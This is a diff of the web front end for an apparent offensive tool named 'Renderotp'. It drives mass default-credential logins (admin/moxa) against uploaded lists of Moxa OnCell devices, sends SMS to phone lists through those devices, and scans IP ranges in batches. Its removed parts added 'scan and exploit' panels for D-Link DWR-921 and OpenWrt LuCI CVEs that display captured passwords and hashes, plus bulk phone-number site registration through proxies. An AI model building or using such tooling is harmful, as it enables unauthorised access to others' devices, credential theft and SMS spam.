-input,button,textarea{font-family:inherit}input[type=text],input[type=number],input[type=password],input[type=file],textarea{width:100%;padding:12px;margin-bottom:16px;background:rgba(0,0,0,.3);border:1px solid var(--border);border-radius:10px;color:var(--text);font-size:14px}
-.grid-3{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:15px}.grid-2{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:15px}
-.btn{width:100%;padding:14px;border:none;border-radius:10px;font-weight:700;font-size:16px;cursor:pointer;transition:.2s}.btn:disabled{opacity:.6;cursor:not-allowed}
-.btn-blue{background:linear-gradient(135deg,#0ea5e9,#2563eb);color:#fff}.btn-purple{background:linear-gradient(135deg,#8b5cf6,#6d28d9);color:#fff}.btn-green{background:linear-gradient(135deg,#10b981,#059669);color:#fff}.btn-red{background:linear-gradient(135deg,#ef4444,#b91c1c);color:#fff}
+:root{--bg:#0b0f19;--card:rgba(17,24,39,.7);--border:rgba(255,255,255,.08);--text:#f3f4f6;--muted:#9ca3af;--blue:#0ea5e9;--purple:#8b5cf6;--green:#10b981}
+*{box-sizing:border-box}
+body{font-family:'Cairo',sans-serif;background-color:var(--bg);background-image:radial-gradient(circle at 15% 50%,rgba(14,165,233,.08),transparent 25%),radial-gradient(circle at 85% 30%,rgba(139,92,246,.08),transparent 25%);color:var(--text);margin:0;padding:20px;display:flex;justify-content:center;min-height:100vh}
+.container{width:100%;max-width:1100px}
+.header{text-align:center;margin-bottom:30px}
+.header h1{font-size:28px;margin:0;background:linear-gradient(to right,var(--blue),var(--purple));-webkit-background-clip:text;-webkit-text-fill-color:transparent}
+.header p{color:var(--muted);font-size:14px;margin-top:5px}
+.tabs{display:flex;gap:10px;margin-bottom:20px;overflow-x:auto;padding-bottom:5px}
+.tab-btn{background:var(--card);border:1px solid var(--border);color:var(--muted);padding:12px 24px;border-radius:12px;cursor:pointer;font-family:inherit;font-weight:600;font-size:15px;white-space:nowrap;flex:1;transition:.3s}
+.tab-btn.active{background:rgba(139,92,246,.15);border-color:var(--purple);color:var(--purple)}
+.tab-btn.insp.active{background:rgba(16,185,129,.15);border-color:var(--green);color:var(--green)}
+.sub-tabs{display:flex;gap:8px;margin-bottom:20px;background:rgba(0,0,0,.2);padding:5px;border-radius:12px}
+.sub-tab-btn{flex:1;padding:10px;background:transparent;border:none;color:var(--muted);font-family:inherit;font-weight:600;cursor:pointer;border-radius:8px;transition:.3s}
+.sub-tab-btn.active{background:rgba(139,92,246,.2);color:#fff}
+.card{background:var(--card);backdrop-filter:blur(12px);border:1px solid var(--border);border-radius:16px;padding:24px;margin-bottom:20px;display:none}
+.card.active{display:block}
+h2{font-size:18px;margin-top:0;margin-bottom:20px}
+label{display:block;margin-bottom:8px;color:var(--muted);font-size:13px;font-weight:600}
+input,button,textarea{font-family:inherit}
+input[type=text],input[type=number],input[type=password],input[type=file],textarea{width:100%;padding:12px;margin-bottom:16px;background:rgba(0,0,0,.3);border:1px solid var(--border);border-radius:10px;color:var(--text);font-size:14px}
+.grid-3{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:15px}
+.grid-2{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:15px}
+.btn{width:100%;padding:14px;border:none;border-radius:10px;font-weight:700;font-size:16px;cursor:pointer;transition:.2s}
+.btn:disabled{opacity:.6;cursor:not-allowed}
+.btn-blue{background:linear-gradient(135deg,#0ea5e9,#2563eb);color:#fff}
+.btn-purple{background:linear-gradient(135deg,#8b5cf6,#6d28d9);color:#fff}
+.btn-green{background:linear-gradient(135deg,#10b981,#059669);color:#fff}
 .status-box{padding:15px;background:rgba(0,0,0,.4);border-radius:10px;margin-top:15px;font-size:14px;display:none;border-right:4px solid var(--blue)}
-.progress-wrap{height:6px;background:rgba(255,255,255,.1);border-radius:3px;margin:15px 0;overflow:hidden}.progress-bar{height:100%;width:0;background:var(--blue);transition:.3s}.progress-bar.green{background:var(--green)}.progress-bar.red{background:var(--red)}
-.table-container{max-height:400px;overflow-y:auto;margin-top:15px;border-radius:10px;border:1px solid var(--border)}table{width:100%;border-collapse:collapse;text-align:right;font-size:13px}th{background:rgba(0,0,0,.4);padding:12px;color:var(--muted);position:sticky;top:0}td{padding:10px;border-bottom:1px solid var(--border)}
-.badge{padding:4px 10px;border-radius:20px;font-size:11px;font-weight:700}.badge-success{background:rgba(16,185,129,.2);color:#34d399}.badge-fail{background:rgba(239,68,68,.2);color:#f87171}
+.progress-wrap{height:6px;background:rgba(255,255,255,.1);border-radius:3px;margin:15px 0;overflow:hidden}
+.progress-bar{height:100%;width:0%;background:var(--blue);transition:width .3s}
+.progress-bar.purple{background:var(--purple)}
+.table-container{max-height:420px;overflow-y:auto;margin-top:15px;border-radius:10px;border:1px solid var(--border)}
+table{width:100%;border-collapse:collapse;text-align:right;font-size:13px}
+th{background:rgba(0,0,0,.4);padding:12px;color:var(--muted);position:sticky;top:0}
+td{padding:10px;border-bottom:1px solid var(--border)}
+.badge{padding:4px 10px;border-radius:20px;font-size:11px;font-weight:700}
+.badge-success{background:rgba(16,185,129,.2);color:#34d399}
+.badge-fail{background:rgba(239,68,68,.2);color:#f87171}
 .download-link{display:none;margin-top:15px;text-align:center;text-decoration:none;color:#fff;padding:10px;background:rgba(16,185,129,.2);border:1px solid var(--green);border-radius:8px;font-size:14px;font-weight:600}
-</style></head><body><div class="container">
-<div class="header"><h1>⚡ Renderotp Dashboard</h1><p>منصة الأتمتة والتحكم المتقدمة</p></div>
+</style></head><body>
+<div class="container">
+<div class="header"><h1>⚡ Renderotp</h1><p>Moxa + Inspector</p></div>
+
 <div class="tabs">
-<button class="tab-btn active" onclick="switchTab('tab-casino',this)">🎰 تسجيل المواقع</button>
-<button class="tab-btn" onclick="switchTab('tab-moxa',this)">🔐 أجهزة Moxa</button>
-<button class="tab-btn dlink" onclick="switchTab('tab-dlink',this)">📡 فحص D-Link</button>
-<button class="tab-btn luci" onclick="switchTab('tab-luci',this)">🌐 فحص LuCI</button>
-<button class="tab-btn" onclick="switchTab('tab-inspector',this)">🕵️ المفتش</button>
+<button class="tab-btn active" onclick="switchTab('tab-moxa',this)">🔐 Moxa</button>
+<button class="tab-btn insp" onclick="switchTab('tab-insp',this)">🕵️ Inspector</button>
 </div>
 
-<!-- CASINO -->
-<div id="tab-casino" class="card active"><h2>⚙️ إعدادات التسجيل</h2>
-<form id="form"><label>ملف الأرقام (txt):</label><input type="file" id="phones_file" accept=".txt" required>
-<div class="grid-3"><div><label>مقدمة الدولة:</label><input type="text" id="country_code" value="+970" required></div><div><label>الدورات:</label><input type="number" id="cycles" value="1" min="1" required></div><div><label>فاصل (ث):</label><input type="number" id="delay" value="5" min="1" required></div></div>
-<label>رابط الموقع:</label><input type="text" id="base_url" placeholder="https://real-site.com" required>
-<label>البروكسي (اختياري):</label><input type="text" id="proxy_url" placeholder="http://user:pass@ip:port">
-<button type="submit" id="startBtn" class="btn btn-blue">🚀 بدء التسجيل</button></form>
-<div class="status-box" id="status"></div>
-<div id="resultsContainer" style="display:none"><div class="progress-wrap"><div class="progress-bar" id="progressBar"></div></div><p id="progressText" style="font-size:13px;color:var(--muted)"></p>
-<div class="table-container"><table id="resultsTable"><thead><tr><th>#</th><th>الرقم</th><th>الحالة</th><th>السبب</th></tr></thead><tbody></tbody></table></div></div></div>
+<div id="tab-moxa" class="card active">
+<div class="sub-tabs">
+<button class="sub-tab-btn active" onclick="switchSub('moxa-login',this,'moxa')">🔓 Login</button>
+<button class="sub-tab-btn" onclick="switchSub('moxa-sms',this,'moxa')">📱 Send SMS</button>
+</div>
 
-<!-- MOXA (مبسط) -->
-<div id="tab-moxa" class="card"><h2>🔐 أجهزة Moxa OnCell</h2>
-<form id="moxaForm"><label>ملف الأهداف:</label><input type="file" id="moxa_file" accept=".txt" required>
-<div class="grid-2"><div><label>المستخدم:</label><input type="text" id="moxa_user" value="admin" required></div><div><label>كلمة المرور:</label><input type="password" id="moxa_pass" value="moxa" required></div></div>
-<button type="submit" id="moxaBtn" class="btn btn-purple">🔓 دخول</button></form>
+<div id="moxa-login" data-subcontent="moxa" style="display:block">
+<h2>Moxa OnCell Login</h2>
+<form id="moxaForm">
+<label>Targets (IP or IP:Port):</label>
+<input type="file" id="moxa_file" accept=".txt" required>
+<div class="grid-2">
+<div><label>Username:</label><input type="text" id="moxa_user" value="admin" required></div>
+<div><label>Password:</label><input type="password" id="moxa_pass" value="moxa" required></div>
+</div>
+<button type="submit" id="moxaBtn" class="btn btn-purple">🔓 Login</button>
+</form>
 <div class="status-box" id="moxaStatus"></div>
-<div id="moxaResultsContainer" style="display:none"><div class="progress-wrap"><div class="progress-bar purple" id="moxaProgressBar"></div></div><p id="moxaProgressText"></p>
-<div class="table-container"><table id="moxaResultsTable"><thead><tr><th>#</th><th>الهدف</th><th>الحالة</th><th>الملاحظة</th></tr></thead><tbody></tbody></table></div></div></div>
+<div id="moxaResultsContainer" style="display:none">
+<div class="progress-wrap"><div class="progress-bar purple" id="moxaProgressBar"></div></div>
+<p id="moxaProgressText" style="font-size:13px;color:var(--muted)"></p>
+<div style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:10px">
+<span class="badge badge-success" id="moxaSuccessBadge">✅ Success: 0</span>
+<span class="badge badge-fail" id="moxaFailBadge">❌ Fail: 0</span>
+<span class="badge" style="background:rgba(255,255,255,.1);color:var(--muted)" id="moxaTotalBadge">📊 Total: 0</span>
+</div>
+<a id="moxaDownloadLink" class="download-link" href="#">📥 Download CSV</a>
+<div class="table-container"><table id="moxaResultsTable">
+<thead><tr><th>#</th><th>Target</th><th>Status</th><th>Reason</th></tr></thead>
+<tbody></tbody></table></div>
+</div>
+</div>
 
-<!-- D-LINK -->
-<div id="tab-dlink" class="card"><h2>📡 فحص واستغلال D-Link DWR-921</h2>
-<form id="dlinkForm">
-<label>ملف الأهداف (IP أو IP:Port - سطر لكل هدف):</label>
-<input type="file" id="dlink_file" accept=".txt" required>
+<div id="moxa-sms" data-subcontent="moxa" style="display:none">
+<h2>Send SMS via Moxa</h2>
+<form id="moxaSmsForm">
 <div class="grid-2">
-<div><label>Timeout (ث):</label><input type="number" id="dlink_timeout" value="8" min="3" max="30" required></div>
-<div style="display:flex;align-items:flex-end;padding-bottom:16px;color:var(--muted);font-size:13px;">المحرك يفحص: CVE-2018-10822 / 10823 / 10824 / 19300 / CVE-2026-2168</div>
+<div><label>Targets (IP:Port):</label><input type="file" id="sms_targets" accept=".txt" required></div>
+<div><label>Phones:</label><input type="file" id="sms_phones" accept=".txt" required></div>
 </div>
-<button type="submit" id="dlinkBtn" class="btn btn-red">🚀 بدء الفحص والاستغلال</button>
+<label>Message (text or file):</label>
+<textarea id="sms_msg_text" rows="2" placeholder="Message text..."></textarea>
+<input type="file" id="sms_msg_file" accept=".txt">
+<div class="grid-3">
+<div><label>Username:</label><input type="text" id="sms_user" value="admin" required></div>
+<div><label>Password:</label><input type="password" id="sms_pass" value="moxa" required></div>
+<div><label>Delay (sec):</label><input type="number" id="sms_delay" value="10" min="3" required></div>
+</div>
+<button type="submit" id="moxaSmsBtn" class="btn btn-purple">📤 Send SMS</button>
 </form>
-<div class="status-box" id="dlinkStatus"></div>
-<div id="dlinkResultsContainer" style="display:none">
-<div class="progress-wrap"><div class="progress-bar red" id="dlinkProgressBar"></div></div>
-<p id="dlinkProgressText" style="font-size:13px;color:var(--muted)"></p>
-<div style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:10px;">
-<span class="badge badge-success" id="dlinkSuccessBadge">✅ مصاب: 0</span>
-<span class="badge badge-fail" id="dlinkFailBadge">❌ سليم/غير معروف: 0</span>
-<span class="badge" style="background:rgba(255,255,255,.1);color:var(--muted)" id="dlinkTotalBadge">📊 الإجمالي: 0</span>
+<div class="status-box" id="moxaSmsStatus"></div>
+<div id="moxaSmsResultsContainer" style="display:none">
+<div class="progress-wrap"><div class="progress-bar purple" id="moxaSmsProgressBar"></div></div>
+<p id="moxaSmsProgressText" style="font-size:13px;color:var(--muted)"></p>
+<div class="table-container"><table id="moxaSmsResultsTable">
+<thead><tr><th>#</th><th>Target</th><th>Phone</th><th>Status</th><th>Note</th></tr></thead>
+<tbody></tbody></table></div>
 </div>
-<a id="dlinkDownloadLink" class="download-link" href="#">📥 تحميل النتائج (CSV)</a>
-<div class="table-container"><table id="dlinkResultsTable">
-<thead><tr><th>#</th><th>الهدف</th><th>الموديل</th><th>الفيرموير</th><th>كلمة المرور</th><th>الثغرة</th><th>الحالة</th></tr></thead>
-<tbody></tbody></table></div></div>
-<div id="dlinkHistory" style="display:none;margin-top:20px;">
-<h3 style="color:var(--muted);font-size:13px;margin-bottom:8px;">📜 سجل العمليات</h3>
-<div class="table-container" style="max-height:220px;"><table id="dlinkHistoryTable">
-<thead><tr><th>التاريخ</th><th>الحالة</th><th>المصابون</th><th>التقدم</th><th>عرض</th></tr></thead><tbody></tbody></table></div></div></div>
+</div>
+</div>
 
+<div id="tab-insp" class="card">
+<div class="sub-tabs">
+<button class="sub-tab-btn active" onclick="switchSub('insp-single',this,'insp')">🔍 Single Page</button>
+<button class="sub-tab-btn" onclick="switchSub('insp-range',this,'insp')">📡 IP Range</button>
+</div>
 
-<!-- LUCI -->
-<div id="tab-luci" class="card"><h2>🌐 فحص واستغلال OpenWrt LuCI</h2>
-<form id="luciForm">
-<label>ملف الأهداف (IP أو IP:Port - سطر لكل هدف):</label>
-<input type="file" id="luci_file" accept=".txt" required>
+<div id="insp-single" data-subcontent="insp" style="display:block">
+<h2>🕵️ Inspect Single Page</h2>
+<form action="/inspect" method="get" target="_blank">
+<label>URL:</label>
+<input type="text" name="url" placeholder="example.com" required>
+<button type="submit" class="btn btn-green">🔍 Inspect</button>
+</form>
+</div>
+
+<div id="insp-range" data-subcontent="insp" style="display:none">
+<h2>📡 IP Range Scanner</h2>
+<form id="rangeForm">
 <div class="grid-2">
-<div><label>Timeout (ث):</label><input type="number" id="luci_timeout" value="8" min="3" max="30" required></div>
-<div style="display:flex;align-items:flex-end;padding-bottom:16px;color:var(--muted);font-size:13px;">المحرك: CVE-2025-67038 (بدون مصادقة) + بيانات دخول افتراضية + JSON-RPC</div>
+<div><label>Start IP:</label><input type="text" id="range_start" placeholder="192.168.1.1" value="192.168.1.1" required></div>
+<div><label>End IP (optional):</label><input type="text" id="range_end" placeholder="192.168.1.255"></div>
 </div>
-<button type="submit" id="luciBtn" class="btn btn-purple">🚀 بدء الفحص</button>
+<div class="grid-3">
+<div><label>Port:</label><input type="number" id="range_port" value="80" min="1" max="65535" required></div>
+<div><label>Batch size:</label><input type="number" id="range_batch" value="100" min="1" max="500" required></div>
+<div><label>Concurrent:</label><input type="number" id="range_conc" value="3" min="1" max="10" required></div>
+</div>
+<button type="submit" id="rangeBtn" class="btn btn-blue">🚀 Start Scanning</button>
 </form>
-<div class="status-box" id="luciStatus"></div>
-<div id="luciResultsContainer" style="display:none">
-<div class="progress-wrap"><div class="progress-bar purple" id="luciProgressBar"></div></div>
-<p id="luciProgressText" style="font-size:13px;color:var(--muted)"></p>
-<div style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:10px;">
-<span class="badge badge-success" id="luciSuccessBadge">✅ مصاب: 0</span>
-<span class="badge badge-fail" id="luciFailBadge">❌ سليم: 0</span>
-<span class="badge" style="background:rgba(255,255,255,.1);color:var(--muted)" id="luciTotalBadge">📊 الإجمالي: 0</span>
+<div class="status-box" id="rangeStatus"></div>
+<div id="rangeResultsContainer" style="display:none">
+<div class="progress-wrap"><div class="progress-bar" id="rangeProgressBar"></div></div>
+<p id="rangeProgressText" style="font-size:13px;color:var(--muted)"></p>
+<div style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:10px">
+<span class="badge badge-success" id="rangeOkBadge">✅ OK: 0</span>
+<span class="badge badge-fail" id="rangeFailBadge">❌ Fail: 0</span>
+<span class="badge" style="background:rgba(255,255,255,.1);color:var(--muted)" id="rangeTotalBadge">📊 Total: 0</span>
 </div>
-<a id="luciDownloadLink" class="download-link" href="#">📥 تحميل النتائج (CSV)</a>
-<div class="table-container"><table id="luciResultsTable">
-<thead><tr><th>#</th><th>الهدف</th><th>الموديل</th><th>الفيرموير</th><th>المستخدم</th><th>كلمة المرور</th><th>Hash</th><th>الثغرة</th><th>الحالة</th></tr></thead>
-<tbody></tbody></table></div></div>
-<div id="luciHistory" style="display:none;margin-top:20px;">
-<h3 style="color:var(--muted);font-size:13px;margin-bottom:8px;">📜 سجل العمليات</h3>
-<div class="table-container" style="max-height:220px;"><table id="luciHistoryTable">
-<thead><tr><th>التاريخ</th><th>الحالة</th><th>المصابون</th><th>التقدم</th><th>عرض</th></tr></thead><tbody></tbody></table></div></div></div>
+<button id="rangeContinueBtn" class="btn btn-purple" style="display:none;margin-bottom:10px">➡️ Next Batch (100)</button>
+<a id="rangeDownloadLink" class="download-link" href="#">📥 Download CSV</a>
+<div class="table-container"><table id="rangeResultsTable">
+<thead><tr><th>#</th><th>IP</th><th>Port</th><th>Server</th><th>Title</th><th>Status</th><th>📸</th></tr></thead>
+<tbody></tbody></table></div>
+</div>
+</div>
+</div>
 
-<!-- INSPECTOR -->
-<div id="tab-inspector" class="card"><h2>🕵️ مفتش الصفحات</h2>
-<form action="/inspect" method="get" target="_blank"><label>رابط الفحص:</label><input type="text" name="url" placeholder="example.com" required><button type="submit" class="btn btn-green">🔍 فحص</button></form></div>
 </div>
 
 <script>
-function switchTab(id,btn){document.querySelectorAll('.tab-btn').forEach(b=>b.classList.remove('active'));document.querySelectorAll('.card').forEach(c=>c.classList.remove('active'));btn.classList.add('active');document.getElementById(id).classList.add('active');}
+function switchTab(id,btn){
+  document.querySelectorAll('.tab-btn').forEach(function(b){b.classList.remove('active');});
+  document.querySelectorAll('.card').forEach(function(c){c.classList.remove('active');});
+  btn.classList.add('active');
+  document.getElementById(id).classList.add('active');
+}
+function switchSub(id,btn,prefix){
+  var parent = btn.parentElement.parentElement;
+  parent.querySelectorAll('.sub-tab-btn').forEach(function(b){b.classList.remove('active');});
+  btn.classList.add('active');
+  parent.querySelectorAll('[data-subcontent="'+prefix+'"]').forEach(function(c){c.style.display='none';});
+  document.getElementById(id).style.display='block';
+}
 
-// ===== CASINO =====
-const form=document.getElementById('form'),statusEl=document.getElementById('status'),resultsContainer=document.getElementById('resultsContainer');
-let currentJob=null,pollTimer=null;
-form.addEventListener('submit',async e=>{e.preventDefault();const btn=document.getElementById('startBtn');btn.disabled=true;statusEl.style.display='block';statusEl.textContent='📤 جاري الرفع...';const fd=new FormData();fd.append('file',document.getElementById('phones_file').files[0]);fd.append('country_code',document.getElementById('country_code').value);fd.append('cycles',document.getElementById('cycles').value);fd.append('delay',document.getElementById('delay').value);fd.append('base_url',document.getElementById('base_url').value);fd.append('proxy_url',document.getElementById('proxy_url').value);try{const r=await fetch('/start',{method:'POST',body:fd});const d=await r.json();if(!r.ok)throw new Error(d.detail||'خطأ');currentJob=d.job_id;statusEl.textContent='✅ بدأت ('+d.total+' محاولة)';resultsContainer.style.display='block';pollTimer=setInterval(fetchStatus,2000);}catch(err){statusEl.textContent='❌ '+err.message;btn.disabled=false;}});
-async function fetchStatus(){if(!currentJob)return;try{const r=await fetch('/status/'+currentJob);const d=await r.json();const pct=d.total?Math.round(d.done/d.total*100):0;document.getElementById('progressBar').style.width=pct+'%';document.getElementById('progressText').textContent=d.done+' / '+d.total+' ('+pct+'%) — '+d.status;const tb=document.querySelector('#resultsTable tbody');tb.innerHTML='';d.results.slice().reverse().forEach((x,i)=>{let b=x.status==='success'?'<span class="badge badge-success">نجح</span>':'<span class="badge badge-fail">فشل</span>';tb.innerHTML+='<tr><td>'+(d.results.length-i)+'</td><td dir="ltr">'+x.phone+'</td><td>'+b+'</td><td>'+(x.reason||'')+'</td></tr>';});if(['completed','error','stopped'].includes(d.status)){clearInterval(pollTimer);document.getElementById('startBtn').disabled=false;}}catch(e){console.error(e);}}
+// ===== MOXA LOGIN =====
+(function(){
+  var form = document.getElementById('moxaForm');
+  var btn = document.getElementById('moxaBtn');
+  var st = document.getElementById('moxaStatus');
+  var rc = document.getElementById('moxaResultsContainer');
+  var timer = null, current = null;
+  form.addEventListener('submit', async function(e){
+    e.preventDefault();
+    btn.disabled = true; st.style.display='block'; st.textContent='📤 Uploading...';
+    var fd = new FormData();
+    fd.append('file', document.getElementById('moxa_file').files[0]);
+    fd.append('user', document.getElementById('moxa_user').value);
+    fd.append('password', document.getElementById('moxa_pass').value);
+    try{
+      var r = await fetch('/start-moxa', {method:'POST', body:fd});
+      var d = await r.json();
+      if(!r.ok) throw new Error(d.detail || 'Error');
+      current = d.job_id; localStorage.setItem('moxaJob', d.job_id);
+      st.textContent = '✅ Started (' + d.total + ' targets)';
+      rc.style.display = 'block';
+      if(timer) clearInterval(timer);
+      timer = setInterval(fetch, 2000); fetch();
+    }catch(err){ st.textContent = '❌ ' + err.message; btn.disabled = false; }
+  });
+  async function fetch(){
+    if(!current) return;
+    try{
+      var r = await fetch('/status-moxa/' + current);
+      var d = await r.json();
+      if(d.detail){ clearInterval(timer); return; }
+      var pct = d.total ? Math.round(d.done/d.total*100) : 0;
+      document.getElementById('moxaProgressBar').style.width = pct + '%';
+      document.getElementById('moxaProgressText').textContent = d.done + ' / ' + d.total + ' (' + pct + '%) — ' + d.status;
+      var sc = 0;
+      var html = '';
+      (d.results || []).slice().reverse().forEach(function(x, i){
+        if(x.status === 'success') sc++;
+        var b = x.status === 'success' ? '<span class="badge badge-success">OK</span>' : '<span class="badge badge-fail">FAIL</span>';
+        html += '<tr><td>' + (d.results.length - i) + '</td><td dir="ltr">' + x.target + '</td><td>' + b + '</td><td dir="ltr" style="font-size:11px">' + (x.reason||'') + '</td></tr>';
+      });
+      document.querySelector('#moxaResultsTable tbody').innerHTML = html;
+      document.getElementById('moxaSuccessBadge').textContent = '✅ Success: ' + sc;
+      document.getElementById('moxaFailBadge').textContent = '❌ Fail: ' + ((d.done||0) - sc);
+      document.getElementById('moxaTotalBadge').textContent = '📊 Total: ' + (d.total||0);
+      if(sc > 0){ var dl = document.getElementById('moxaDownloadLink'); dl.style.display='block'; dl.href='/download-moxa/' + current; }
+      if(['completed','error','stopped'].indexOf(d.status) !== -1){ clearInterval(timer); btn.disabled = false; }
+    }catch(e){ console.error(e); }
+  }
+  var saved = localStorage.getItem('moxaJob');
+  if(saved){ current = saved; rc.style.display='block'; fetch(); timer = setInterval(fetch, 2000); }
+})();
 
-// ===== MOXA =====
-const moxaForm=document.getElementById('moxaForm'),moxaStatus=document.getElementById('moxaStatus'),moxaResultsContainer=document.getElementById('moxaResultsContainer');
-let currentMoxaJob=null,moxaPollTimer=null;
-moxaForm.addEventListener('submit',async e=>{e.preventDefault();const btn=document.getElementById('moxaBtn');btn.disabled=true;moxaStatus.style.display='block';moxaStatus.textContent='📤 جاري الرفع...';const fd=new FormData();fd.append('file',document.getElementById('moxa_file').files[0]);fd.append('user',document.getElementById('moxa_user').value);fd.append('password',document.getElementById('moxa_pass').value);try{const r=await fetch('/start-moxa',{method:'POST',body:fd});const d=await r.json();if(!r.ok)throw new Error(d.detail||'خطأ');currentMoxaJob=d.job_id;localStorage.setItem('moxaJob',d.job_id);moxaStatus.textContent='✅ بدأ ('+d.total+' هدف)';moxaResultsContainer.style.display='block';moxaPollTimer=setInterval(fetchMoxaStatus,2000);}catch(err){moxaStatus.textContent='❌ '+err.message;btn.disabled=false;}});
-async function fetchMoxaStatus(){if(!currentMoxaJob)return;try{const r=await fetch('/status-moxa/'+currentMoxaJob);const d=await r.json();if(d.detail){clearInterval(moxaPollTimer);return;}const pct=d.total?Math.round(d.done/d.total*100):0;document.getElementById('moxaProgressBar').style.width=pct+'%';document.getElementById('moxaProgressText').textContent=d.done+' / '+d.total+' ('+pct+'%) — '+d.status;const tb=document.querySelector('#moxaResultsTable tbody');tb.innerHTML='';d.results.slice().reverse().forEach((x,i)=>{let b=x.status==='success'?'<span class="badge badge-success">نجح</span>':'<span class="badge badge-fail">فشل</span>';tb.innerHTML+='<tr><td>'+(d.results.length-i)+'</td><td dir="ltr">'+x.target+'</td><td>'+b+'</td><td dir="ltr" style="font-size:11px">'+(x.reason||'')+'</td></tr>';});if(['completed','error','stopped'].includes(d.status)){clearInterval(moxaPollTimer);document.getElementById('moxaBtn').disabled=false;}}catch(e){console.error(e);}}
+// ===== MOXA SMS =====
+(function(){
+  var form = document.getElementById('moxaSmsForm');
+  var btn = document.getElementById('moxaSmsBtn');
+  var st = document.getElementById('moxaSmsStatus');
+  var rc = document.getElementById('moxaSmsResultsContainer');
+  var timer = null, current = null;
+  form.addEventListener('submit', async function(e){
+    e.preventDefault();
+    btn.disabled = true; st.style.display='block'; st.textContent='📤 Uploading...';
+    var fd = new FormData();
+    fd.append('targets', document.getElementById('sms_targets').files[0]);
+    fd.append('phones', document.getElementById('sms_phones').files[0]);
+    if(document.getElementById('sms_msg_file').files.length) fd.append('msg_file', document.getElementById('sms_msg_file').files[0]);
+    fd.append('msg_text', document.getElementById('sms_msg_text').value);
+    fd.append('user', document.getElementById('sms_user').value);
+    fd.append('password', document.getElementById('sms_pass').value);
+    fd.append('delay', document.getElementById('sms_delay').value);
+    try{
+      var r = await fetch('/start-moxa-sms', {method:'POST', body:fd});
+      var d = await r.json();
+      if(!r.ok) throw new Error(d.detail || 'Error');
+      current = d.job_id; localStorage.setItem('smsJob', d.job_id);
+      st.textContent = '✅ Started (' + d.total + ' messages)';
+      rc.style.display = 'block';
+      if(timer) clearInterval(timer);
+      timer = setInterval(fetch, 2000); fetch();
+    }catch(err){ st.textContent = '❌ ' + err.message; btn.disabled = false; }
+  });
+  async function fetch(){
+    if(!current) return;
+    try{
+      var r = await fetch('/status-moxa-sms/' + current);
+      var d = await r.json();
+      if(d.detail){ clearInterval(timer); return; }
+      var pct = d.total ? Math.round(d.done/d.total*100) : 0;
+      document.getElementById('moxaSmsProgressBar').style.width = pct + '%';
+      document.getElementById('moxaSmsProgressText').textContent = d.done + ' / ' + d.total + ' (' + pct + '%) — ' + d.status;
+      var html = '';
+      (d.results || []).slice().reverse().forEach(function(x, i){
+        var b = x.status === 'success' ? '<span class="badge badge-success">OK</span>' : '<span class="badge badge-fail">FAIL</span>';
+        html += '<tr><td>' + (d.results.length - i) + '</td><td dir="ltr">' + x.target + '</td><td dir="ltr">' + x.phone + '</td><td>' + b + '</td><td dir="ltr" style="font-size:11px">' + (x.reason||'') + '</td></tr>';
+      });
+      document.querySelector('#moxaSmsResultsTable tbody').innerHTML = html;
+      if(['completed','error','stopped'].indexOf(d.status) !== -1){ clearInterval(timer); btn.disabled = false; }
+    }catch(e){ console.error(e); }
+  }
+  var saved = localStorage.getItem('smsJob');
+  if(saved){ current = saved; rc.style.display='block'; fetch(); timer = setInterval(fetch, 2000); }
+})();
 
-// ===== D-LINK =====
-const dlinkForm=document.getElementById('dlinkForm'),dlinkStatus=document.getElementById('dlinkStatus'),dlinkResultsContainer=document.getElementById('dlinkResultsContainer');
-let currentDlinkJob=null,dlinkPollTimer=null;
-dlinkForm.addEventListener('submit',async e=>{e.preventDefault();const btn=document.getElementById('dlinkBtn');btn.disabled=true;dlinkStatus.style.display='block';dlinkStatus.textContent='📤 جاري رفع الملف...';const fd=new FormData();fd.append('file',document.getElementById('dlink_file').files[0]);fd.append('timeout',document.getElementById('dlink_timeout').value);try{const r=await fetch('/start-dlink',{method:'POST',body:fd});const d=await r.json();if(!r.ok)throw new Error(d.detail||'خطأ');currentDlinkJob=d.job_id;localStorage.setItem('dlinkJob',d.job_id);dlinkStatus.textContent='✅ بدأ الفحص ('+d.total+' هدف)';dlinkResultsContainer.style.display='block';dlinkPollTimer=setInterval(fetchDlinkStatus,2000);}catch(err){dlinkStatus.textContent='❌ '+err.message;btn.disabled=false;}});
-async function fetchDlinkStatus(){if(!currentDlinkJob)return;try{const r=await fetch('/status-dlink/'+currentDlinkJob);const d=await r.json();if(d.detail){clearInterval(dlinkPollTimer);return;}const pct=d.total?Math.round(d.done/d.total*100):0;document.getElementById('dlinkProgressBar').style.width=pct+'%';document.getElementById('dlinkProgressText').textContent=d.done+' / '+d.total+' ('+pct+'%) — '+d.status;const tb=document.querySelector('#dlinkResultsTable tbody');tb.innerHTML='';let sc=0;d.results.slice().reverse().forEach((x,i)=>{if(x.vulnerable)sc++;let b=x.vulnerable?'<span class="badge badge-success">مصاب</span>':'<span class="badge badge-fail">سليم</span>';tb.innerHTML+='<tr><td>'+(d.results.length-i)+'</td><td dir="ltr">'+x.target+'</td><td dir="ltr">'+(x.model||'-')+'</td><td dir="ltr">'+(x.firmware||'-')+'</td><td dir="ltr" style="color:#34d399;font-weight:700">'+(x.password||'-')+'</td><td dir="ltr" style="font-size:11px">'+(x.source||'-')+'</td><td>'+b+'</td></tr>';});document.getElementById('dlinkSuccessBadge').textContent='✅ مصاب: '+sc;document.getElementById('dlinkFailBadge').textContent='❌ سليم: '+((d.done||0)-sc);document.getElementById('dlinkTotalBadge').textContent='📊 الإجمالي: '+(d.total||0);if(sc>0){const dl=document.getElementById('dlinkDownloadLink');dl.style.display='block';dl.href='/download-dlink/'+currentDlinkJob;}if(['completed','error','stopped'].includes(d.status)){clearInterval(dlinkPollTimer);dlinkPollTimer=null;document.getElementById('dlinkBtn').disabled=false;loadDlinkHistory();}}catch(e){console.error(e);}}
+// ===== IP RANGE SCANNER =====
+(function(){
+  var form = document.getElementById('rangeForm');
+  if(!form) return;
+  var btn = document.getElementById('rangeBtn');
+  var st = document.getElementById('rangeStatus');
+  var rc = document.getElementById('rangeResultsContainer');
+  var timer = null, current = null;
 
